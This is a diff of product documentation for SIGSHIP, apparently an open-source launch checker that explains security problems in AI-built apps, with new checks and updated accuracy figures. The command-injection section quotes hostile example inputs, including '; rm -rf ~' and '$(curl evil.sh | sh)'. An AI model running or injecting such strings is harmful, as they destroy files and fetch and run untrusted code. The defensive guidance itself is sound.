@@ -1,6 +1,6 @@
 # SIGSHIP: full text
 
-SIGSHIP is a free, open source launch check for apps built with AI tools such as Lovable, Bolt, Cursor, Replit, v0 and Claude Code. It reads a project on the user's own computer, explains in plain words what could leak, break or cost money once real people use the app, gives the fix for each problem (including one prompt to paste into an AI tool), and ends with a verdict: GO (Ready) or NO-GO. It exits 0 only on GO. A GO means its 17 checks found nothing that blocks launch; it does not prove an app is safe. Made by Zoof04 Inc. Contact: support@sigship.dev.
+SIGSHIP is a free, open source launch check for apps built with AI tools such as Lovable, Bolt, Cursor, Replit, v0 and Claude Code. It reads a project on the user's own computer, explains in plain words what could leak, break or cost money once real people use the app, gives the fix for each problem (including one prompt to paste into an AI tool), and ends with a verdict: GO (Ready) or NO-GO. It exits 0 only on GO. A GO means its 30 checks found nothing that blocks launch; it does not prove an app is safe. Made by Zoof04 Inc. Contact: support@sigship.dev.
 
 ## Commands
 - Check a project: `npx sigship`
@@ -38,6 +38,30 @@ Q: How do I know if my API key is exposed?
 A: If the key is written in a file that ships to the browser, or in a public GitHub repo, treat it as exposed. SIGSHIP points to the file and line, without printing the key itself.
 Q: Is deleting the key from my code enough?
 A: No. Once a key has been exposed, copies may already exist. Create a new key in the provider's dashboard, delete the old one, and keep the new one in a server-side environment variable.
+Q: What about a key in .env.example or the README?
+A: Those files are copied and read by everyone, so a real-looking key there is reported too, as a milder SEV-3. Obvious placeholders such as your-key-here or sk-xxxx are left alone.
+
+### A private key is committed (private-key-in-code, SEV-1)
+In plain English: A private key is a long secret that proves your server is who it says it is, such as the key a Firebase service account or a sign-in provider gives you. It is saved in your project, so anyone with a copy of the code can act as your server.
+What happens if you ship it: Anyone with a copy of the repo can act as your server: sign login tokens, use your Google or Firebase project as an admin, or call the service the key belongs to.
+How to fix it: Revoke this key with its provider and create a new one. Keep the new key in a server environment variable or a secret manager, and add the file to .gitignore. Deleting the file later does not remove it from git history.
+Q: What does a private key look like?
+A: A block of text that starts with -----BEGIN PRIVATE KEY----- (or RSA, EC or OPENSSH PRIVATE KEY), often inside a JSON file such as serviceAccountKey.json. SIGSHIP points to the file and line without printing the key.
+Q: Is deleting the file enough?
+A: No. Git keeps every old version, so the key stays in the history. Revoke the key in the provider's console, create a new one, and keep it in a server environment variable or a secret manager.
+Q: What about the public key?
+A: A public key is meant to be shared and is fine to commit. Only the private half has to stay secret.
+
+### A database password is written in the code (db-password-in-code, SEV-1)
+In plain English: Your code contains a database address with the password written inside it, such as postgresql://user:password@host. Anyone who can read the code can connect to your database directly and read or delete everything, skipping every check your app makes.
+What happens if you ship it: Anyone who reads the repo can connect straight to your database and read or delete everything, past every check your app makes.
+How to fix it: Change the database password now. Read the connection string from an environment variable such as DATABASE_URL in server code, and remove it from the code.
+Q: Where should the connection string go instead?
+A: In an environment variable, usually DATABASE_URL, set in your host's dashboard and read only by server code. Keep it out of the code and out of git.
+Q: Is a database on my own computer a problem?
+A: No. Addresses like localhost, or a docker compose service such as db, are only reachable from your machine, so SIGSHIP leaves them alone.
+Q: Do I need to change the password?
+A: Yes. Once it has been in the code, assume someone has it. Change it in your database provider's dashboard, then update the environment variable.
 
 ### Your .env file is committed (env-file-committed, SEV-1)
 In plain English: Your .env file holds your app's secret keys. It has been saved into git, the history of your project, so anyone with a copy of the project, now or later, can read every key in it.
@@ -57,6 +81,17 @@ A: Common ones are NEXT_PUBLIC_ in Next.js, VITE_ in Vite, PUBLIC_ in SvelteKit 
 Q: Is the Supabase anon key safe to make public?
 A: It is designed to be public, but only if row level security is on for every table. Your service role key must never be public.
 
+### Your build copies a server secret into the app (bundle-config-secret, SEV-1)
+In plain English: Your build settings copy a secret key into the files every visitor downloads. Vite's define, Expo's extra and the env setting in next.config all paste values straight into the app, so a key that was safe on the server ends up public.
+What happens if you ship it: The build writes the key into the JavaScript or app bundle that every visitor downloads, where anyone can read it and spend on your account.
+How to fix it: Remove this entry from the build config. Call the provider from a server route or edge function that holds the key, and have the app call that route instead.
+Q: Why is the key public if it comes from an environment variable?
+A: The build reads the variable on your computer and writes its value into the JavaScript, or the app bundle, that ships to users. Anyone can open that file and find the key.
+Q: How do Gemini and AI Studio apps get this wrong?
+A: Some templates add GEMINI_API_KEY to Vite's define block so browser code can call Gemini. That puts the key in the bundle. Call Gemini from a small server route instead.
+Q: What can stay in the build config?
+A: Values that are public by design, such as your app version, a Supabase anon key, a publishable Stripe key or a maps key restricted to your domain.
+
 ### Your AI key runs in the browser (ai-key-in-browser, SEV-1)
 In plain English: Your app calls an AI service like OpenAI straight from the visitor's browser, which means your AI key is sent to every visitor. Anyone can copy it from their browser and run up your bill.
 What happens if you ship it: A stranger copies your key from the network tab and spends your credit on their own project.
@@ -65,6 +100,28 @@ Q: Why is calling OpenAI from the frontend dangerous?
 A: Anything the browser can use, the visitor can read. Your key shows up in the browser's developer tools, and a stranger can use it for their own projects.
 Q: What is the safe way to call an AI API?
 A: Create a small server route (or edge function) that keeps the key, checks who is asking, limits how often they can ask, and calls the AI service for them.
+
+### Browser code uses the Supabase admin key (supabase-admin-in-browser, SEV-1)
+In plain English: Browser code uses Supabase's admin (service role) key, or calls supabase.auth.admin, which only works with that key. The admin key skips every row level security rule, and anything in browser code can be read by every visitor.
+What happens if you ship it: Anyone who opens dev tools can read the key, then read, change or delete every row and every user account. No row level security policy applies to it.
+How to fix it: Move this call to a server route or an edge function that checks the caller is an admin, and use the service role key only there. The browser keeps only the publishable (anon) key.
+Q: What is the difference between the anon key and the service role key?
+A: The anon (publishable) key is meant for the browser and is limited by your row level security rules. The service role (secret) key ignores those rules and must only be used on a server.
+Q: How do I run admin actions, like deleting a user?
+A: Put them in an edge function or server route that checks the caller is an admin, and call that from the browser. Keep the service role key in the server's environment only.
+Q: I removed the key from the code. Am I done?
+A: Not yet. Rotate it in the Supabase dashboard, because it has already shipped to browsers. Then give the new key only to server code.
+
+### Your login secret has a fallback written in the code (signing-secret-fallback, SEV-1)
+In plain English: The secret that signs your login tokens or session cookies has a backup value written in the code, like process.env.JWT_SECRET || "dev-secret". If the real setting is ever missing, your app quietly uses the value anyone can read in the code, and then anyone can make a valid login for any account.
+What happens if you ship it: If the variable is missing where the app runs, the value written in the code is used instead, and anyone who reads the code can sign a login token or session cookie for any account.
+How to fix it: Remove the fallback. Read the secret only from the environment, and stop the server at start-up when it is missing.
+Q: What is a signing secret?
+A: A private value your server uses to stamp login tokens and cookies, so it can tell real ones from fakes. Whoever knows it can make tokens your server accepts.
+Q: Why not keep a default for local development?
+A: Because the same code runs in production. Put the development value in your local .env file instead, and make the server stop at start-up when the secret is missing.
+Q: Does this apply to Flask and Django too?
+A: Yes. A literal app.secret_key, or a SECRET_KEY with a default in os.environ.get, is the same problem.
 
 ### A database table has no row level security (rls-missing, SEV-1)
 In plain English: Row level security is Supabase's lock that decides who can see each row of a table. This table has no lock, and the public key that unlocks your database is inside your website, so anyone can read everything in it.
@@ -83,6 +140,19 @@ Q: What does "using (true)" mean in a policy?
 A: It means the rule always passes, for everyone, including people who are not logged in. It turns the lock into an open door.
 Q: What should the policy say instead?
 A: Usually that the logged-in person owns the row, such as auth.uid() = user_id, for both reading and writing.
+Q: What about a waitlist or contact form?
+A: A public form needs anyone to be able to add a row, so a policy that only allows adding to a table like waitlist or contact is reported as a milder SEV-3. Keep reading, changing and deleting closed, and limit what can be added.
+
+### Your Firebase rules let anyone in (firebase-open-rules, SEV-1)
+In plain English: Firebase security rules decide who can read and change your database and files. Yours let anyone in, signed in or not, often because the test-mode rule from setup is still there. Anyone who finds your project can read, change or delete your data.
+What happens if you ship it: Anyone can point a script at your Firebase project and read, change or delete the data, signed in or not. Attackers scan for projects left open like this.
+How to fix it: Replace the rule with a condition on the signed-in user, such as allow read, write: if request.auth != null && request.auth.uid == userId; then deploy it with firebase deploy --only firestore:rules,storage.
+Q: What is Firebase test mode?
+A: A starter rule that allows everything until a date (allow read, write: if request.time < timestamp.date(...)), so you can build quickly. It is meant to be replaced before launch.
+Q: What should the rules say instead?
+A: Tie each collection to the signed-in user, for example allow read, write: if request.auth != null && request.auth.uid == userId; for documents under /users/{userId}. Then deploy the rules.
+Q: Can I keep some data public?
+A: Yes. Read-only public data, such as a product catalogue, is fine. SIGSHIP leaves a public read of one collection alone and reports rules that let anyone write, or read everything.
 
 ### Your Stripe webhook accepts anything (stripe-webhook-unverified, SEV-1)
 In plain English: A webhook is the message Stripe sends your app when someone pays. Your app trusts any message that arrives, without checking it really came from Stripe, so someone can fake a "payment succeeded" message and get your paid plan for free.
@@ -102,6 +172,28 @@ A: A way to trick a database into running commands by typing them into a form or
 Q: How do I prevent SQL injection?
 A: Use parameterised queries, where the command and the values are sent separately, or a query builder that does it for you. Never build SQL with template strings.
 
+### User input goes into a shell command (shell-command-from-request, SEV-1)
+In plain English: Your server runs a shell command and pastes in text that came from a request, such as a file name or a web address. Someone can send a value with extra commands hidden in it, and your server runs those too. This is called command injection.
+What happens if you ship it: Someone sends a value such as ; rm -rf ~ or $(curl evil.sh | sh) and your server runs it, with every right your app has.
+How to fix it: Never build a shell command from request values. Use execFile or spawn with an array of arguments and no shell (in Python, subprocess.run with a list and no shell=True), and check each value against a list of allowed values first.
+Q: What is command injection?
+A: Tricking a server into running commands by hiding them in input, for example a file name like photo.jpg; rm -rf ~. It happens when an app builds a shell command by joining text together.
+Q: How do I fix it in Node?
+A: Use execFile or spawn with the program and an array of arguments, and no shell. Check each value against a list of allowed values first.
+Q: And in Python?
+A: Call subprocess.run with a list of arguments and without shell=True, and never pass an f-string to os.system.
+
+### The debugger is on in a public server (debug-mode-public, SEV-1)
+In plain English: Your server runs with its debugger switched on and listens on every network address. Flask's debugger, and Node's inspector, let whoever can reach them run their own code on your server, with access to every key it holds.
+What happens if you ship it: The first error page hands a visitor a console that runs any code they type on your server, with every key it holds.
+How to fix it: Turn the debugger off on any server others can reach: read the setting from the environment, for example debug=os.environ.get("FLASK_DEBUG") == "1", and leave it off in production. For Node, remove --inspect from the start command.
+Q: Why is debug mode dangerous on a live server?
+A: Flask's debug mode shows an interactive console on every error page. Anyone who triggers an error can type code into it, and it runs on your server.
+Q: How do I keep debugging on my own computer?
+A: Read the setting from the environment, for example debug=os.environ.get("FLASK_DEBUG") == "1", set it only locally, and run the live app with a server such as gunicorn.
+Q: What does 0.0.0.0 mean?
+A: Listen on every network address, so other machines can connect. Hosts like Replit and Docker need it, which is why debug mode there is open to the internet.
+
 ### Your AI route has no spending brake (ai-route-no-rate-limit, SEV-2)
 In plain English: Your app has a feature that calls a paid AI service, and nothing limits how often it can be used. One script left running overnight can spend hundreds or thousands of dollars of your credit.
 What happens if you ship it: One script loops on this endpoint overnight and you wake up to the invoice.
@@ -119,6 +211,17 @@ Q: Why is localStorage not safe for roles?
 A: Visitors control everything in their browser, including localStorage. Anything stored there should be treated as something the user typed.
 Q: Where should user roles live?
 A: In your database, checked by your server or by database rules every time someone tries a protected action.
+
+### The browser turns on a paid plan or admin role (browser-grants-paid-access, SEV-2)
+In plain English: Your browser code switches on a paid plan, adds credits or makes someone an admin by writing straight to the database. Anything the browser can do, a visitor can do too, from the browser's developer tools, without paying.
+What happens if you ship it: Anyone can run the same line from dev tools and give themselves Premium, credits or admin for free, if your database allows the write. If it does not, the upgrade quietly fails for the customers who paid.
+How to fix it: Set plans, credits and roles only on the server: in your payment webhook, or in an edge function that checks the payment or the caller first. Then stop the browser from writing those columns.
+Q: How should the upgrade happen after a payment?
+A: On the server. Your payment provider tells your server the payment went through (a webhook), and the server sets the plan. The browser only shows the result.
+Q: My database rules block that write. Is it fine?
+A: Then the line fails for your paying customers too, and their upgrade never happens. Move it to the webhook either way.
+Q: Which fields count?
+A: Fields such as is_premium, plan, tier, subscription_status and credits, and a role set to admin.
 
 ### Raw HTML goes straight onto the page (unsanitized-html, SEV-2)
 In plain English: Your app shows text from users as raw HTML. Someone can hide a script in a comment or profile, and it runs in the browser of everyone who views it, which can steal their login. This is called XSS (cross-site scripting).
@@ -146,6 +249,48 @@ Q: Why are secrets in logs a problem?
 A: Logs are copied to hosting dashboards and log services, kept for a long time and shared with teammates, so a secret in a log spreads quietly.
 Q: What should I log instead?
 A: That the action happened, and maybe who did it, but never the password, token or key itself.
+
+### Your API saves request data without checking it (api-input-unchecked, SEV-3)
+In plain English: One of your API routes takes what the browser sends and saves it in the database without checking it first. A request with a missing field, a huge text or the wrong type of value goes straight in and can break pages for other users.
+What happens if you ship it: A request with a missing, huge or wrongly typed field goes straight into your database, breaks pages for other users and fills your storage.
+How to fix it: Check the body with a schema (zod or valibot, for example) before you use it: required fields, types and maximum lengths. Reject anything else with a 400.
+Q: What is input validation?
+A: Checking that each field a request sends is there, has the right type and is not too long, before you use it. Anything else gets a 400 error.
+Q: What is the easiest way to add it?
+A: Describe the request body with a schema library such as zod or valibot and parse the request with it. Your AI tool can write the schema from your table.
+Q: Does this block launch?
+A: No, it is SEV-3. On its own it is not a hole, but it is a common cause of broken data in new apps, and it makes other mistakes easier to abuse.
+
+### You collect personal data with no privacy policy (no-privacy-policy, SEV-3)
+In plain English: Your app collects personal data, through sign-up, an email field or analytics, and has no privacy policy. App stores, payment providers and privacy laws in places like the EU and California expect one.
+What happens if you ship it: App stores reject the app, payment providers ask for the page, and a user in the EU or California has a complaint you cannot answer.
+How to fix it: Add a /privacy page that says what you collect, why, who processes it (your database, email and analytics providers) and how to delete an account. Link it from the footer and the sign-up form.
+Q: Do I need a privacy policy for a small app?
+A: If people sign up, leave an email or are counted by analytics, yes. Most app stores and payment providers ask for a link to it.
+Q: What should it say?
+A: What you collect, why, which services process it (your database, email and analytics providers), how long you keep it, and how someone can delete their account.
+Q: How does SIGSHIP decide I have one?
+A: Any page, file or link with privacy in its name or text counts, including a link to a policy hosted elsewhere.
+
+### Your app still has the builder's placeholder title or preview (placeholder-metadata, SEV-3)
+In plain English: Your app still uses the title, description, preview picture or icon from the template it was built with, such as "Vite + React + TS", "v0 App" or the builder's logo. That is what people see in their browser tab and when you share the link.
+What happens if you ship it: When you share the link on launch day, the browser tab and the link preview show "Vite + React + TS", "v0 App" or the builder's own picture instead of your product.
+How to fix it: Set your own title, description and og:image in index.html (or the metadata export in app/layout.tsx), and replace the default favicon.
+Q: Where do I change the title and preview?
+A: In index.html for Vite and similar apps (the title tag and the og: meta tags), or in the metadata export in app/layout.tsx for Next.js.
+Q: What is an og:image?
+A: The picture shown when your link is shared on social media or in chat apps. Use one that shows your product, 1200 by 630 pixels.
+Q: Does it matter for search?
+A: Yes. Search engines show your title and description, so a template default makes your app harder to find.
+
+### Your build ships even when the code has type errors (build-ignores-errors, SEV-3)
+In plain English: Your Next.js settings tell the build to skip the TypeScript check, so code with type errors still goes live. A type error is often a real bug, such as a missing field or a wrong kind of value, that the build would have caught.
+What happens if you ship it: A page with a type error passes the build and goes live, because next build was told to skip the TypeScript check.
+How to fix it: Remove typescript.ignoreBuildErrors from next.config, fix the errors next build reports, and keep the check on.
+Q: Why do AI tools turn this on?
+A: Templates such as v0 set typescript.ignoreBuildErrors so the first build always passes. It hides problems instead of fixing them.
+Q: How do I fix the errors it was hiding?
+A: Remove the setting, run next build, and paste the errors into your AI tool. Most are small and quick to fix.
 
 ### One crash takes down the whole screen (no-error-boundary, SEV-3)
 In plain English: If one part of your page hits an error, the whole screen goes blank, and your user sees a white page with no explanation. An error boundary catches the error and shows a friendly message instead.
@@ -375,35 +520,61 @@ The score and its history come with every Cloud plan, rolling out by January. Th
 ## Accuracy
 The numbers
 
-Measured on 2026-11-29 with sigship 0.5.4. For each check, the benchmark runs it over files that must set it off and look-alike files that must not.
+Measured on 2026-12-01 with sigship 0.6.0. For each check, the benchmark runs it over files that must set it off and look-alike files that must not.
 
 CheckRight when it flagsFinds what is thereCases
 
-A live secret is sitting in your code100%100%46
+A live secret is sitting in your code100%100%64
 
-Your .env file is committed100%100%41
+A private key is committed100%100%24
 
-A server secret has a browser-visible name100%100%42
+A database password is written in the code100%100%24
 
-Your AI key runs in the browser100%100%44
+Your .env file is committed100%100%45
 
-A database table has no row level security100%100%41
+A server secret has a browser-visible name100%100%48
 
-A database policy lets anyone write100%100%42
+Your build copies a server secret into the app100%100%24
+
+Your AI key runs in the browser100%100%51
+
+Browser code uses the Supabase admin key100%100%23
+
+Your login secret has a fallback written in the code100%100%26
+
+A database table has no row level security100%100%45
+
+A database policy lets anyone write100%100%44
+
+Your Firebase rules let anyone in100%100%24
 
 Your Stripe webhook accepts anything100%100%40
 
-User input may be pasted into a SQL query100%100%41
+User input may be pasted into a SQL query100%100%49
 
-Your AI route has no spending brake95.5%100%42
+User input goes into a shell command100%100%24
+
+The debugger is on in a public server100%100%22
+
+Your AI route has no spending brake96.4%100%51
 
 Admin access is decided in the browser100%100%43
 
-Raw HTML goes straight onto the page100%100%49
+The browser turns on a paid plan or admin role100%100%22
+
+Raw HTML goes straight onto the page100%100%54
 
 Any website can call your API95.7%100%44
 
 A secret may be going to your logs100%100%44
+
+Your API saves request data without checking it100%100%22
+
+You collect personal data with no privacy policy100%100%20
+
+Your app still has the builder's placeholder title or preview100%100%21
+
+Your build ships even when the code has type errors100%100%16
 
 One crash takes down the whole screen100%100%46
 
